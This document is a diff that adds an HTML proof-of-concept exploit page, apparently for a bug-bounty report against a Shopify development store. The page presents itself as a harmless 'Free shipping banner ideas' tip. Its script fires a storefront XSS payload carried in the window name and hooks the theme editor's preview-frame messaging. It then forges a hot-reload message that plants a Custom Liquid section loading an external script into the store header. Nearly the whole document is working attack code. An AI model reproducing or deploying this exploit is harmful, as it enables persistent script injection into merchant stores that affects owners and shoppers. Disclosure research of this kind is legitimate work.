@@ -1,0 +1,68 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>A tip for your store</title>
+<h2>Free shipping banner ideas</h2>
+<p>Security test, own development store xenoids-sh4-a only (HackerOne: xenoids). One click opens the store in a new tab and moves this tab to the theme editor.</p>
+<button id="go" style="font-size:20px;padding:12px">See the example</button>
+<pre id="log" style="white-space:pre-wrap;font-size:16px;line-height:1.5"></pre>
+<script>
+const [theme, mode] = (location.hash.slice(1) || '192608502055,attack').split(',');
+const store = 'xenoids-sh4-a', origin = 'https://' + store + '.myshopify.com';
+const editor = 'https://admin.shopify.com/store/' + store + '/themes/current/editor';
+const log = s => document.getElementById('log').textContent += s + '\n';
+// Runs on the STORE's origin (filed storefront XSS, report 1119). It travels in the window name.
+const CODE = '(' + (() => {
+  if (self.zqran) return; self.zqran = 1;
+  const S = t => new Promise(r => setTimeout(r, t));
+  const box = document.createElement('pre');
+  box.style = 'position:fixed;inset:0;z-index:2147483647;background:#fff;color:#000;font:18px/1.5 monospace;padding:20px;margin:0;white-space:pre-wrap';
+  document.documentElement.append(box);
+  const say = x => box.textContent += x + '\n';
+  say('script runs on ' + document.domain);
+  opener.postMessage({ zq: 'script runs on ' + document.domain }, '*');
+  // the opener tab is now the Shopify admin; its theme editor holds a preview frame of this store = same origin
+  const find = (w, d) => { for (let i = 0; i < w.frames.length && d < 4; i++) { const c = w.frames[i]; try { if (c.location.hostname === location.hostname) return c; } catch (e) {} const r = find(c, d + 1); if (r) return r; } return null; };
+  let send = null, ready = null, seen = 0;
+  const t = setInterval(() => {
+    try {
+      const f = find(opener, 0); if (!f || !f.MessagePort) return;
+      const P = f.MessagePort.prototype; if (Object.prototype.hasOwnProperty.call(P, 'zq')) return;
+      const o = P.postMessage; P.zq = 1; seen = Date.now(); say('preview frame of the theme editor found');
+      P.postMessage = function (m) {
+        if (m && /^StorefrontEvent::/.test(m.type || '')) send = x => o.call(this, x);
+        if (m && m.type === 'StorefrontEvent::Ready' && !ready) ready = JSON.parse(JSON.stringify(m));
+        return o.apply(this, arguments);
+      };
+      setTimeout(() => { if (!ready) { say('reload preview'); f.location.reload(); } }, 15000);
+    } catch (e) {}
+  }, 5);
+  (async () => {
+    while (!ready) await S(200);
+    clearInterval(t); say('Ready message captured'); await S(3000);
+    const m = ready, g = m.payload.pageMetadata, id = 'zq5672';
+    // the store's header group: its sections show on every page of the store
+    const G = g.themeSectionGroups.find(x => x.standardizedType === 'header' || /header/.test(x.type || ''));
+    const b = g.templateSections.find(x => x.uniqueId === G.sectionIds[G.sectionIds.length - 1]), gid = b.uniqueId.slice(0, -b.sectionId.length) + id;
+    const set = { settingId: 'custom_liquid', type: 'LIQUID', label: 'Custom Liquid' };
+    g.templateSections.push({ ...b, id: b.id.replace(b.sectionId + '?', id + '?'), sectionId: id, uniqueId: gid, type: 'custom-liquid', disabled: false, name: null, accessedThemeSettings: [],
+      settings: [{ ...set, value: '<script src=https://xenoids.github.io/poc/p/6gdeg4ersf/p.js><' + '/script>' }], blocksData: {}, blockOrder: [], staticBlockOrder: [], customCss: null });
+    g.templateSectionSchemas.push({ ...g.templateSectionSchemas.find(x => x.type === b.type), type: 'custom-liquid', name: 'Custom Liquid', settings: [set], blockSchemas: [] });
+    G.sectionIds.push(gid);
+    m.payload.isHotReload = true; send(m); say('changed Ready message sent: Custom Liquid section with our script in the header group. No key press is sent.');
+  })();
+}).toString() + ')()';
+const P = mode === 'control' ? '<i>zqcontrol</i>' : '<img src=x onerror=eval(self.name)>';
+let done = 0;
+addEventListener('message', e => { if (e.origin === origin && e.data && e.data.zq && !done) { done = 1; location = editor; } });
+document.getElementById('go').onclick = () => {
+  const w = window.open(origin + '/?preview_theme_id=' + theme, CODE);
+  log('Loading the example ...');
+  setTimeout(() => { w.location = origin + '/?sections=' + encodeURIComponent(P) + '&x;sections'; }, 4000);
+  let n = 0;
+  const t = setInterval(() => {
+    if (done || ++n > 4) { clearInterval(t); if (mode === 'control' && !done) location = editor; return; }
+    w.postMessage({ type: 'StorefrontMessage::HotReload', payload: { version: '1', themeId: theme, type: 'update', sync: 'remote', key: 'sections/zq.liquid', payload: { sectionNames: ['header', 'header_section'] } } }, origin);
+  }, 6000);
+};
+</script>
